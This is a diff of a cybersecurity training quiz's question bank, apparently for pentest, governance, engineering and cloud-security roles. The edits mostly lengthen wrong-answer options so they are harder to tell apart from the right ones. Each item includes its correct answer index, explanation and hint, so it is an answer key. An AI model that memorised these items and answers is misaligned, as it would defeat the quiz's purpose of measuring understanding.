+    options: ["Running it during peak trading hours without notice","Telling the targets to pretend that nothing is happening during the test","Agreed stop conditions and a named contact who can halt it","No rules and the simulation feels more realistic"],
     correct: 2, why: "Stop conditions prevent impact to live services.",
     hint: "Someone must be able to halt it, and when."
   },
@@ -2761,7 +2764,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 367, rank: 2, role: "pentest", topic: "Data Minimisation in Evidence", difficulty: "ADVANCED",
     q: "What should a tester do with personal data seen in a database during an authorised test?",
-    options: ["Email a sample to the whole team","Keep it on a personal device for later","Copy the full table for a thorough review","Avoid copying it and show only masked proof of access"],
+    options: ["Email a sample to the whole team","Keep it on a personal device for later","Copy the full table for a thorough review back at the testing firm's office","Avoid copying it and show only masked proof of access"],
     correct: 3, why: "Personal data seen during a test should not be copied. Masked proof of access is enough to evidence the finding and limits privacy exposure.",
     hint: "Mask the proof."
   },
@@ -2818,7 +2821,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 375, rank: 2, role: "pentest", topic: "Phishing Exercise Reporting", difficulty: "ADVANCED",
     q: "How should the results of a phishing awareness exercise be reported?",
-    options: ["With a list of staff names and their mistakes","Posted on the staff notice board","In aggregate by department without naming individuals","Only to the people who clicked"],
+    options: ["With a list of staff names and their mistakes, shared with every line manager","Posted on the staff notice board","In aggregate by department without naming individuals","Only to the people who clicked"],
     correct: 2, why: "Aggregate reporting supports learning without blame.",
     hint: "Aggregate."
   },
@@ -2933,7 +2936,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 391, rank: 2, role: "pentest", topic: "Threat Actor Relevance", difficulty: "ADVANCED",
     q: "Why tailor a test scenario to the client's likely threat actors?",
-    options: ["It lets the tester ignore the rules of engagement","It guarantees that every weakness will be found","It avoids the need for a scope document","It makes results relevant to the risks the client faces"],
+    options: ["It lets the tester ignore the rules of engagement when targets are realistic","It guarantees that every weakness will be found","It avoids the need for a scope document","It makes results relevant to the risks the client faces"],
     correct: 3, why: "Relevant scenarios help the client prioritise real risk.",
     hint: "Relevance."
   },
@@ -2956,7 +2959,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 394, rank: 2, role: "pentest", topic: "Risk Acceptance Exhibit", difficulty: "ADVANCED",
     exhibit: "Finding: Unsupported database version (Critical)\nDecision: Accept\nApproved by: IT\nOwner: -\nExpiry: -\nCompensating controls: -",
     q: "What is the main problem with this risk acceptance record?",
-    options: ["It records the compensating controls in place","It has no owner no expiry and no compensating controls","It names the business owner and an expiry date","It was approved by an accountable executive"],
+    options: ["It records the compensating controls in place","It has no owner no expiry and no compensating controls","It names the business owner and an expiry date for the accepted risk","It was approved by an accountable executive"],
     correct: 1, why: "Accepted risk must be owned and time limited.",
     hint: "Owner and expiry."
   },
@@ -2977,7 +2980,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 397, rank: 2, role: "pentest", topic: "Mapping Findings to Controls", difficulty: "ADVANCED",
     q: "Why map findings to a control framework?",
-    options: ["It lets the client avoid fixing minor findings","It shows which control objectives are not being met","It removes the need to write finding descriptions","It hides the technical evidence from readers"],
+    options: ["It lets the client avoid fixing minor findings","It shows which control objectives are not being met","It removes the need to write finding descriptions in the report","It hides the technical evidence from readers"],
     correct: 1, why: "Mapping connects technical issues to governance requirements.",
     hint: "Link to controls."
   },
@@ -3362,7 +3365,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 448, rank: 3, role: "pentest", topic: "Release Gate Review", difficulty: "EXPERT",
     exhibit: "RELEASE R-44\npen test: not done\nopen high findings: 2\nrisk acceptance: verbal",
     q: "This release is waiting at the gate. What should the gate confirm?",
-    options: ["That the product owner has given verbal approval in the release meeting","That the release is scheduled outside peak trading hours to reduce user impact","That required testing is complete and open risks are formally accepted by the right owner","That the delivery team is confident and the release notes have been written"],
+    options: ["That the product owner has given verbal approval in the release meeting","That the release is scheduled outside peak trading hours to reduce the impact on customers and staff","That required testing is complete and open risks are formally accepted by the right owner","That the delivery team is confident and the release notes have been written"],
     correct: 2, why: "R-44 has no pen test, two open high findings and only verbal risk acceptance. The gate should confirm required testing is complete and open risks are formally accepted by the proper owner.",
     hint: "Gate evidence."
   },
@@ -3531,7 +3534,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 471, rank: 4, role: "pentest", topic: "Board Reporting Review", difficulty: "EXPERT",
     exhibit: "DRAFT BOARD PAPER\ntests run: 41\nfindings: 612\ncritical open > 90 days: 7 (payments, identity)",
     q: "A board paper from the test programme is shown. What should it emphasise?",
-    options: ["The number of tests run this year compared with last year and the target count","Raw scanner output for each system, so directors can see every finding themselves","Business impact of key weaknesses, trend against appetite and what decisions are needed","The tools and versions used, so the board can judge the provider's capability"],
+    options: ["The number of tests run this year compared with last year and the target count","Raw scanner output for each system, so directors can see and judge every finding themselves","Business impact of key weaknesses, trend against appetite and what decisions are needed","The tools and versions used, so the board can judge the provider's capability"],
     correct: 2, why: "Seven critical findings in payments and identity have been open over 90 days. A board paper should show business impact, trend against appetite and the decisions needed, not activity counts.",
     hint: "Decisions."
   },
@@ -3569,7 +3572,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 476, rank: 4, role: "pentest", topic: "Test Overlap Review", difficulty: "EXPERT",
     exhibit: "Q1: 4 scans, 2 red team, 3 audits on the same payment system\nowners received 5 conflicting reports",
     q: "A test calendar is shown. What is the main risk of running too many overlapping tests?",
-    options: ["Overlapping tests give stronger assurance, because each finding is confirmed twice","Higher costs only, since tests do not interfere with each other or with operations","Duplicated effort and noisy results that bury priorities and may disrupt operations","Retests become unnecessary because overlapping tests already verify every fix"],
+    options: ["Overlapping tests give stronger assurance, because each finding is confirmed twice over","Higher costs only, since tests do not interfere with each other or with operations","Duplicated effort and noisy results that bury priorities and may disrupt operations","Retests become unnecessary because overlapping tests already verify every fix"],
     correct: 2, why: "Four scans, two red teams and three audits on one system produce duplicated effort and five conflicting reports that bury priorities and can disrupt operations.",
     hint: "Duplication."
   },
@@ -3606,7 +3609,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 481, rank: 4, role: "pentest", topic: "Leadership Exercise Review", difficulty: "EXPERT",
     exhibit: "INJECT 3: media calls, 5,000 records posted online, legal asks who can approve a statement\nOUTCOME: no one with authority was in the room",
     q: "A tabletop injects are shown. What makes a tabletop valuable for leaders?",
-    options: ["It rehearses decisions, roles and communication under pressure and exposes gaps in authority","It teaches staff how attackers operate so they can recognise intrusions themselves","It tests firewall and endpoint rules against simulated attack traffic","It replaces the technical incident response plan with a leadership-level version"],
+    options: ["It rehearses decisions, roles and communication under pressure and exposes gaps in authority","It teaches staff how attackers operate so they can recognise intrusions themselves when they happen","It tests firewall and endpoint rules against simulated attack traffic","It replaces the technical incident response plan with a leadership-level version"],
     correct: 0, why: "The tabletop revealed no one with authority was present to approve a statement. Rehearsing decisions, roles and communication exposes such gaps before a real event.",
     hint: "Decisions."
   },
@@ -3652,7 +3655,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 487, rank: 4, role: "pentest", topic: "Findings Mapping Review", difficulty: "EXPERT",
     exhibit: "FINDING F-12 -> control PR.AC-4 (access permissions)\nFINDING F-13 -> control DE.CM-1 (monitoring)",
     q: "A mapping table is shown. Why map testing results to a recognised control framework?",
-    options: ["To link findings to controls leaders already track and show coverage and gaps consistently","So that findings already covered by a control can be marked as not needing a fix","To shorten the report by replacing descriptions with framework reference numbers","To present weaknesses as control references that readers find harder to follow"],
+    options: ["To link findings to controls leaders already track and show coverage and gaps consistently","So that findings already covered by a control can be marked as not needing a fix in this cycle","To shorten the report by replacing descriptions with framework reference numbers","To present weaknesses as control references that readers find harder to follow"],
     correct: 0, why: "Mapping findings to controls such as PR.AC-4 and DE.CM-1 lets leaders see coverage and gaps in a framework they already track.",
     hint: "Framework."
   },
@@ -3910,7 +3913,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 523, rank: 0, role: "grc", topic: "Joiner Mover Leaver", difficulty: "BEGINNER",
     q: "What should happen to a leaver's system access?",
-    options: ["It is left for IT to notice","It is shared with their team","It is removed promptly on or before their last day","It stays active for a year as a courtesy"],
+    options: ["It is left for IT to notice","It is shared with their team","It is removed promptly on or before their last day","It stays active for a year as a courtesy in case they return"],
     correct: 2, why: "Timely removal prevents misuse of dormant accounts.",
     hint: "Remove promptly."
   },
@@ -4023,7 +4026,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 539, rank: 0, role: "grc", topic: "Shared Responsibility in Outsourcing", difficulty: "BEGINNER",
     q: "A company outsources payroll processing to a provider. Who remains accountable for the protection of employee data?",
-    options: ["The employees whose data it is","Nobody, as the data is in another company's system","The company, even though the provider does the work","The provider alone, once a contract is signed"],
+    options: ["The employees whose data it is","Nobody, as the data is in another company's system now","The company, even though the provider does the work","The provider alone, once a contract is signed"],
     correct: 2, why: "Responsibility can be delegated but accountability for personal data stays with the data controller.",
     hint: "Accountability stays."
   },
@@ -4044,7 +4047,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 542, rank: 0, role: "grc", topic: "Data Owner Role", difficulty: "BEGINNER",
     q: "What is a data owner responsible for?",
-    options: ["Writing every line of the application code","Installing the servers that store the data","Cleaning the offices where the data is used","Deciding how data is classified and who may access it"],
+    options: ["Writing every line of the application code","Installing the servers that store the data","Cleaning the offices where the data is used and stored each day","Deciding how data is classified and who may access it"],
     correct: 3, why: "Owners are accountable for the data and its protection level.",
     hint: "Accountable for data."
   },
@@ -4101,7 +4104,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 550, rank: 0, role: "grc", topic: "Asset Owner Duty", difficulty: "BEGINNER",
     q: "What is an asset owner expected to do?",
-    options: ["Decide how the asset is protected and who may use it","Dispose of the asset without telling anyone","Buy the asset from the supplier at the lowest price","Install the asset in the data centre rack"],
+    options: ["Decide how the asset is protected and who may use it","Dispose of the asset without telling anyone","Buy the asset from the supplier at the lowest available price","Install the asset in the data centre rack"],
     correct: 0, why: "Ownership brings accountability for protection.",
     hint: "Accountable."
   },
@@ -4587,7 +4590,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 618, rank: 2, role: "grc", topic: "KPI Misinterpretation", difficulty: "ADVANCED",
     q: "Patching compliance shows 97 percent but the missing 3 percent are all internet-facing servers. What is the BEST view?",
-    options: ["Ignore the missing servers as they are a small share of the estate","Remove the metric","Report exposure by criticality, as the unpatched servers carry the most risk","Report success as 97 percent exceeds target"],
+    options: ["Ignore the missing servers as they are a small share of the estate and will catch up","Remove the metric","Report exposure by criticality, as the unpatched servers carry the most risk","Report success as 97 percent exceeds target"],
     correct: 2, why: "Reporting success is the runner-up as the headline meets target, but risk is concentrated where exposure is greatest.",
     hint: "Weight by risk."
   },
@@ -4779,7 +4782,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 645, rank: 2, role: "grc", topic: "Privacy and Data Protection", difficulty: "ADVANCED",
     q: "What should be in place before transferring personal data to another country?",
-    options: ["A change to the file extension of the data","Only a verbal promise from the recipient","A lawful transfer mechanism and safeguards","Nothing as data moves freely"],
+    options: ["A change to the file extension of the data files","Only a verbal promise from the recipient","A lawful transfer mechanism and safeguards","Nothing as data moves freely"],
     correct: 2, why: "Transfers must follow legal requirements.",
     hint: "Legal mechanism."
   },
@@ -4787,7 +4790,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 646, rank: 2, role: "grc", topic: "Control Maturity Exhibit", difficulty: "ADVANCED",
     exhibit: "Domain | Current | Target\nAsset management | 3 | 3\nAccess control | 4 | 3\nIncident response | 1 | 3\nTraining | 3 | 3",
     q: "Which area should this maturity assessment prioritise?",
-    options: ["Access control which exceeds its target","Training which meets its target","Asset management which meets its target","Incident response which is far below its target"],
+    options: ["Access control which already exceeds its agreed target","Training which meets its target","Asset management which meets its target","Incident response which is far below its target"],
     correct: 3, why: "The largest gap to target should be addressed first.",
     hint: "Biggest gap."
   },
@@ -4836,7 +4839,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 653, rank: 3, role: "grc", topic: "Continuous Control Monitoring", difficulty: "EXPERT",
     q: "Which design best supports continuous compliance instead of annual evidence gathering?",
-    options: ["A yearly spreadsheet filled in by owners the week before the audit","A shared folder where teams upload screenshots when they remember","A request to auditors to accept written statements instead of evidence","Automated evidence from systems mapped to controls with alerts on failure"],
+    options: ["A yearly spreadsheet filled in by owners the week before the audit","A shared folder where teams upload screenshots when they remember","A request to auditors to accept written statements instead of system evidence","Automated evidence from systems mapped to controls with alerts on failure"],
     correct: 3, why: "Automated collection reduces effort, improves accuracy and exposes failures between audits.",
     hint: "Automate evidence."
   },
@@ -4994,7 +4997,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 675, rank: 3, role: "grc", topic: "Records Governance", difficulty: "EXPERT",
     exhibit: "MAIL RETENTION: auto-delete after 90 days\nLEGAL HOLD: not applied\nDISPUTE: filed 4 months ago, emails from 6 months ago relevant",
     q: "Litigation is expected. What does this retention setting put at risk?",
-    options: ["Relevant records could be auto-deleted before a legal hold is applied","Better privacy, since records are removed before they can be misused","Faster searches, because fewer records are kept in the mail archive","Lower storage cost, which is the main factor in retention decisions"],
+    options: ["Relevant records could be auto-deleted before a legal hold is applied","Better privacy, since records are removed before they can be misused by anyone","Faster searches, because fewer records are kept in the mail archive","Lower storage cost, which is the main factor in retention decisions"],
     correct: 0, why: "Mail auto-deletes at 90 days and no hold is applied, so emails from six months ago relevant to the dispute may already be gone. Hold must be applied before deletion.",
     hint: "Preserve."
   },
@@ -5059,7 +5062,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 684, rank: 3, role: "grc", topic: "Compliance Review", difficulty: "EXPERT",
     exhibit: "EXCEPTIONS: 52 open, 31 past expiry\noldest: 3 years\nremediation plans: 4",
     q: "This register shows several exceptions. What does the pattern describe?",
-    options: ["Compliance debt: unaddressed gaps and exceptions accumulating future cost and risk","A financial penalty that a regulator has imposed for repeated breaches","A new compensating control that has been added to cover each exception","An audit sampling method that selects exceptions for detailed testing"],
+    options: ["Compliance debt: unaddressed gaps and exceptions accumulating future cost and risk","A financial penalty that a regulator has imposed for repeated breaches of the same rule","A new compensating control that has been added to cover each exception","An audit sampling method that selects exceptions for detailed testing"],
     correct: 0, why: "52 open exceptions, 31 past expiry and only 4 remediation plans describe compliance debt: unaddressed gaps accumulating future cost and risk.",
     hint: "Accumulates."
   },
@@ -5141,14 +5144,14 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 695, rank: 3, role: "grc", topic: "Metrics Governance", difficulty: "EXPERT",
     exhibit: "METRIC 'patch coverage'\nowner: -\ndefinition: -\nSecurity: 92%  IT: 71%",
     q: "What problem does this metric show?",
-    options: ["The metric is too precise, so small changes look more serious than they are","Metrics should not have names, because names bias the people who read them","The metric uses data that is more than a month old, so it should be dropped","The metric has no owner or definition, so reports cannot be trusted or compared"],
+    options: ["The metric is too precise, so small changes look more serious than they really are","Metrics should not have names, because names bias the people who read them","The metric uses data that is more than a month old, so it should be dropped","The metric has no owner or definition, so reports cannot be trusted or compared"],
     correct: 3, why: "The metric has no owner or definition and two teams report 92% and 71%, so numbers cannot be trusted or compared.",
     hint: "Ownership."
   },
   {
     id: 696, rank: 3, role: "grc", topic: "Culture Assessment", difficulty: "EXPERT",
     q: "Which indicator best shows a positive security culture?",
-    options: ["Incidents are seldom reported","Staff readily report mistakes and suspicious events","Policies are rarely read","Staff avoid contact with the security team"],
+    options: ["Incidents are seldom reported","Staff readily report mistakes and suspicious events","Policies are rarely read","Staff avoid contact with the security team whenever they can"],
     correct: 1, why: "A positive culture shows in people readily reporting mistakes and suspicious events, which signals trust. Rarely reported incidents may mean fear.",
     hint: "Reporting."
   },
@@ -5419,7 +5422,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 734, rank: 4, role: "grc", topic: "Concentration Risk Audit", difficulty: "EXPERT",
     exhibit: "CRITICAL SERVICES: 11 of 12 on Provider A, one region\nexit plan: none\nfailover test: never",
     q: "A concentration summary is shown. What should an audit of cloud concentration risk examine?",
-    options: ["Dependencies on providers and regions, exit and resilience plans and tested recovery","The number of staff in the cloud team compared with the size of the estate","How the provider's dashboards present usage and spending to finance","The provider's marketing materials on resilience and uptime guarantees"],
+    options: ["Dependencies on providers and regions, exit and resilience plans and tested recovery","The number of staff in the cloud team compared with the size of the estate they look after","How the provider's dashboards present usage and spending to finance","The provider's marketing materials on resilience and uptime guarantees"],
     correct: 0, why: "Eleven of twelve critical services on one provider and region, with no exit plan or failover test, means the audit should examine dependencies, exit and resilience plans and tested recovery.",
     hint: "Dependencies."
   },
@@ -5501,7 +5504,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 745, rank: 4, role: "grc", topic: "Governance Metrics Review", difficulty: "EXPERT",
     exhibit: "METRIC: 'patch coverage'\nvalue: 87%\ntarget: -\nowner: -\ndecision linked: none",
     q: "A governance dashboard lists the metrics below. What makes a metric decision-useful?",
-    options: ["A clear definition and owner, a threshold, and a link to a decision it informs","A colourful chart that executives can read at a glance in board packs","Being generated automatically from tools so nobody needs to own it","A large number of data points, so the trend is statistically smooth"],
+    options: ["A clear definition and owner, a threshold, and a link to a decision it informs","A colourful chart that executives can read at a glance in board packs and status reports","Being generated automatically from tools so nobody needs to own it","A large number of data points, so the trend is statistically smooth"],
     correct: 0, why: "The metric has no target, owner or linked decision. A decision-useful metric has a definition, an owner, a threshold and a decision it informs.",
     hint: "Threshold."
   },
@@ -5595,7 +5598,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 758, rank: 0, role: "security-engineering", topic: "Hardening Meaning", difficulty: "BEGINNER",
     q: "What does hardening a server involve?",
-    options: ["Adding more memory and it runs faster during busy periods","Installing every available application for staff convenience","Removing unneeded services and applying secure configuration settings","Painting the cabinet that holds it in the machine room"],
+    options: ["Adding more memory and it runs faster during busy periods","Installing every available application for staff convenience and fewer support tickets","Removing unneeded services and applying secure configuration settings","Painting the cabinet that holds it in the machine room"],
     correct: 2, why: "Reducing the attack surface and tightening settings makes compromise harder.",
     hint: "Reduce attack surface."
   },
@@ -5821,7 +5824,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 790, rank: 0, role: "security-engineering", topic: "Principle of Defence in Depth", difficulty: "BEGINNER",
     q: "What does defence in depth mean?",
-    options: ["Buying all security products from a single supplier","Hiding the systems, and nobody can find them","Relying on one very strong firewall at the edge of the network","Using several layers of controls so one failure does not expose everything"],
+    options: ["Buying all security products from a single supplier","Hiding the systems, and nobody can find them","Relying on one very strong firewall at the edge of the network to block every attack","Using several layers of controls so one failure does not expose everything"],
     correct: 3, why: "Layered controls give several chances to stop or detect an attack.",
     hint: "Many layers."
   },
@@ -5836,7 +5839,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 792, rank: 0, role: "security-engineering", topic: "Secure Configuration Baseline", difficulty: "BEGINNER",
     q: "What is the purpose of a secure configuration baseline?",
-    options: ["To list the users who may take equipment home","To record the price of each device in the company","To describe the colours of the office network cables","To define the approved hardened settings for a system type"],
+    options: ["To list the users who may take equipment home","To record the price of each device in the company","To describe the colours of the office network cables and patch panels","To define the approved hardened settings for a system type"],
     correct: 3, why: "Baselines make hardening consistent and auditable.",
     hint: "Approved settings."
   },
@@ -5850,7 +5853,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 794, rank: 0, role: "security-engineering", topic: "Identity and Access", difficulty: "BEGINNER",
     q: "Which is the safest way to give staff access to internal systems from home?",
-    options: ["Sending the data to personal email accounts","Sharing one remote access password with the whole team","Opening the internal systems directly to the internet","A VPN or secure access service with multi-factor authentication"],
+    options: ["Sending the data to personal email accounts","Sharing one remote access password with the whole team through the chat tool","Opening the internal systems directly to the internet","A VPN or secure access service with multi-factor authentication"],
     correct: 3, why: "Protected and authenticated access reduces exposure.",
     hint: "Protected path."
   },
@@ -5970,7 +5973,7 @@ window.CYBERQUIZ_QUESTIONS = [
     q: "In STRIDE, which category covers an attacker pretending to be another user?",
     options: ["Spoofing","Tampering","Repudiation","Elevation of privilege"],
     correct: 0, why: "Spoofing is falsely claiming an identity; the matching control is authentication.",
-    hint: "S is for spoofing."
+    hint: "Think about claiming a false identity."
   },
   {
     id: 811, rank: 1, role: "security-engineering", topic: "Vulnerability Prioritisation", difficulty: "INTERMEDIATE",
@@ -6103,7 +6106,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 829, rank: 1, role: "security-engineering", topic: "Least Functionality", difficulty: "INTERMEDIATE",
     q: "What does disabling unused services on a server achieve?",
-    options: ["It changes the IP address","It increases the disk size","It speeds up the monitor","It reduces the attack surface"],
+    options: ["It changes the IP address","It increases the free disk size","It speeds up the monitor","It reduces the attack surface"],
     correct: 3, why: "Fewer running services means fewer vulnerabilities to exploit.",
     hint: "Smaller surface."
   },
@@ -6587,7 +6590,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 895, rank: 2, role: "security-engineering", topic: "Logging Detection Link", difficulty: "ADVANCED",
     q: "How can engineering teams make logs more useful to detection?",
-    options: ["Include user host and action fields in a consistent format","Write long free-text messages that are hard to parse","Turn off logging in production for speed","Log only successful actions"],
+    options: ["Include user host and action fields in a consistent format","Write long free-text messages that are hard to parse by any tool","Turn off logging in production for speed","Log only successful actions"],
     correct: 0, why: "Structured logs support reliable detections.",
     hint: "Structure."
   },
@@ -6623,7 +6626,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 900, rank: 2, role: "security-engineering", topic: "Threat Model Output", difficulty: "ADVANCED",
     q: "What is a useful output of a threat modelling session?",
-    options: ["A list of attendees","A statement that the system is secure","A list of interface colours","A list of threats with mitigations and owners"],
+    options: ["A list of attendees","A statement that the system is secure and complete","A list of interface colours","A list of threats with mitigations and owners"],
     correct: 3, why: "A useful threat model produces a list of threats with mitigations and owners that can be acted on.",
     hint: "Actions."
   },
@@ -6788,7 +6791,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 923, rank: 3, role: "security-engineering", topic: "Architecture Review", difficulty: "EXPERT",
     exhibit: "NETWORK: flat internal 10.0.0.0/8\nCONTROLS: perimeter firewall only\nINTERNAL SEGMENTATION: none",
     q: "This design relies on one perimeter firewall. What is the key limitation?",
-    options: ["Perimeter firewalls cannot log connections, so attacks go unrecorded","A perimeter firewall blocks all traffic, so legitimate users cannot work","Perimeter firewalls always slow traffic too much for internal applications","Once inside, an attacker or insider can move freely; internal controls are needed"],
+    options: ["Perimeter firewalls cannot log connections, so attacks go unrecorded","A perimeter firewall blocks all traffic, so legitimate users cannot work","Perimeter firewalls always slow traffic too much for internal applications to work well","Once inside, an attacker or insider can move freely; internal controls are needed"],
     correct: 3, why: "The flat internal network has only a perimeter firewall, so an attacker or insider inside can move freely. Defence in depth needs internal controls too.",
     hint: "Inside."
   },
@@ -7036,7 +7039,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 957, rank: 4, role: "security-engineering", topic: "Certificate Monitoring Review", difficulty: "EXPERT",
     exhibit: "CT ALERT\ndomain: login.corp.example\nissuer: UnknownCA\nissued: today 04:12\nnot requested by corp PKI",
     q: "The exhibit shows a certificate transparency alert. How do these logs help defenders?",
-    options: ["They block phishing emails that link to look-alike domains with certificates","They reveal certificates issued for your domains, exposing unauthorised or mistaken issuance","They issue replacement certificates when a domain's certificate expires","They encrypt traffic between browsers and websites that use the logged certificates"],
+    options: ["They block phishing emails that link to look-alike domains with certificates","They reveal certificates issued for your domains, exposing unauthorised or mistaken issuance","They issue replacement certificates when a domain's certificate expires","They encrypt traffic between browsers and the websites that use the certificates recorded in the logs"],
     correct: 1, why: "Certificate transparency logs are public records of issued certificates, so a domain owner can spot a certificate issued by an unknown CA that corporate PKI did not request.",
     hint: "Monitor issuance."
   },
@@ -7161,7 +7164,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 974, rank: 4, role: "security-engineering", topic: "Post-Breach Engineering Review", difficulty: "EXPERT",
     exhibit: "ROOT CAUSE: token validation skipped for one internal route\nFIX PLAN: patch route",
     q: "An incident review is shown. After a breach, which engineering response is most valuable?",
-    options: ["Identify the developer responsible and require extra code review of their work","Patch only the exploited component quickly and close the incident","Fix the root cause and add detection and design changes so the class of issue cannot recur","Rename the affected service so attackers cannot find it again"],
+    options: ["Identify the developer responsible and require extra code review of all of their future work","Patch only the exploited component quickly and close the incident","Fix the root cause and add detection and design changes so the class of issue cannot recur","Rename the affected service so attackers cannot find it again"],
     correct: 2, why: "Patching one route fixes the instance but not the weakness that let token validation be skipped. Fixing the root cause and adding detection and design changes prevents the whole class of issue.",
     hint: "Stop the whole category, not just this instance."
   },
@@ -7394,7 +7397,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1005, rank: 0, role: "cloud-security", topic: "Security Group Rule", difficulty: "BEGINNER",
     exhibit: "Inbound rule\nProtocol: TCP\nPort: 22\nSource: 0.0.0.0/0\nDescription: admin access",
     q: "What does this security group rule allow?",
-    options: ["Outbound traffic to the database only","Nothing, as the rule is disabled","Only the company office to reach the web port","Anyone on the internet to connect to SSH on the server"],
+    options: ["Outbound traffic to the database only","Nothing, as the rule is disabled","Only the company office to reach the web port over HTTPS","Anyone on the internet to connect to SSH on the server"],
     correct: 3, why: "Source 0.0.0.0/0 on port 22 exposes SSH to the whole internet.",
     hint: "Read the source and port."
   },
@@ -7457,7 +7460,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1014, rank: 0, role: "cloud-security", topic: "SaaS Responsibility", difficulty: "BEGINNER",
     q: "A company uses a SaaS email service. Which task remains the customer's responsibility?",
-    options: ["Managing user accounts, MFA and access settings","Patching the provider's data centre servers","Replacing failed disks in the provider's racks","Maintaining the provider's network routers"],
+    options: ["Managing user accounts, MFA and access settings","Patching the provider's data centre servers","Replacing failed disks in the provider's server racks","Maintaining the provider's network routers"],
     correct: 0, why: "Even in SaaS, customers control identities, configuration and data sharing.",
     hint: "Accounts and settings."
   },
@@ -7492,7 +7495,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1019, rank: 0, role: "cloud-security", topic: "Identity and Access", difficulty: "BEGINNER",
     q: "An application running in the cloud needs to access storage. What is the BEST way to give it access?",
-    options: ["Store a long-lived access key in the application's source code","Attach a role to the workload so that it gets temporary credentials","Email an access key to the developer each month","Use the root account key in the application"],
+    options: ["Store a long-lived access key in the application's source code repository","Attach a role to the workload so that it gets temporary credentials","Email an access key to the developer each month","Use the root account key in the application"],
     correct: 1, why: "Long-lived keys in code are the runner-up since they work, but they leak easily; roles provide short-lived credentials.",
     hint: "Use roles."
   },
@@ -7618,7 +7621,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1037, rank: 0, role: "cloud-security", topic: "Cloud Incident Reporting", difficulty: "BEGINNER",
     q: "A staff member notices an unexpected public link to a company file. What should they do?",
-    options: ["Ignore it","Report it to the security team promptly","Share it with a friend","Delete the file, and say nothing"],
+    options: ["Ignore it","Report it to the security team promptly","Share it with a friend","Delete the file, and say nothing to anyone"],
     correct: 1, why: "An unexpected public link may expose company data, so staff should report it promptly. Deleting silently or sharing it loses the chance to investigate.",
     hint: "Tell the right people quickly."
   },
@@ -7640,7 +7643,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1040, rank: 0, role: "cloud-security", topic: "Exposed Management Port", difficulty: "BEGINNER",
     exhibit: "Port scan 203.0.113.80\n3306/tcp open mysql\n22/tcp filtered ssh\n443/tcp open https",
     q: "A scan shows a cloud database management port open to the whole internet. Which action is best?",
-    options: ["Restrict it to trusted addresses or a private connection","Hide the server name in the console","Leave it open, and add a longer password only","Change the port number and keep it open"],
+    options: ["Restrict it to trusted addresses or a private connection","Hide the server name in the console","Leave it open, and add a longer password only for the admin account","Change the port number and keep it open"],
     correct: 0, why: "Management ports should not be reachable from anywhere, and obscurity does not remove the exposure.",
     hint: "Close it."
   },
@@ -7655,7 +7658,7 @@ window.CYBERQUIZ_QUESTIONS = [
     id: 1042, rank: 0, role: "cloud-security", topic: "Public Bucket Exhibit", difficulty: "BEGINNER",
     exhibit: "Bucket: customer-invoices-2025\nBlock public access: OFF\nACL: AllUsers READ\nEncryption: SSE-S3\nVersioning: enabled",
     q: "What is the main risk shown by this storage setting?",
-    options: ["Only staff in one department can read the files","Anyone on the internet can list and read the files","Access is limited to a private network","Files are encrypted with a customer-managed key"],
+    options: ["Only staff in one department can read the stored files","Anyone on the internet can list and read the files","Access is limited to a private network","Files are encrypted with a customer-managed key"],
     correct: 1, why: "Public read access exposes data to everyone.",
     hint: "Look at the ACL."
   },
@@ -7676,7 +7679,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1045, rank: 0, role: "cloud-security", topic: "Root Account Use", difficulty: "BEGINNER",
     q: "What is the BEST practice for the cloud root account?",
-    options: ["Use it for all routine administration for simplicity","Share its password with the whole IT team","Protect it with MFA and avoid using it for daily tasks","Leave it without MFA to prevent lockouts"],
+    options: ["Use it for all routine administration for simplicity's sake","Share its password with the whole IT team","Protect it with MFA and avoid using it for daily tasks","Leave it without MFA to prevent lockouts"],
     correct: 2, why: "Daily use is the runner-up as it is convenient, but the root account has unlimited power and a high-value target.",
     hint: "Protect and avoid."
   },
@@ -7712,7 +7715,7 @@ window.CYBERQUIZ_QUESTIONS = [
   {
     id: 1050, rank: 0, role: "cloud-security", topic: "Sensitive Storage Auditing", difficulty: "BEGINNER",
     q: "Why turn on access logging for cloud storage holding sensitive files?",
-    options: ["To make the files public","To make each file smaller","To see who read or changed the files and when","To remove the need for permissions"],
+    options: ["To make the files public","To make each file smaller","To see who read or changed the files and when","To remove the need for any permissions on the bucket"],
     correct: 2, why: "Access logs support detection and investigation.",
     hint: "Who and when."
   },
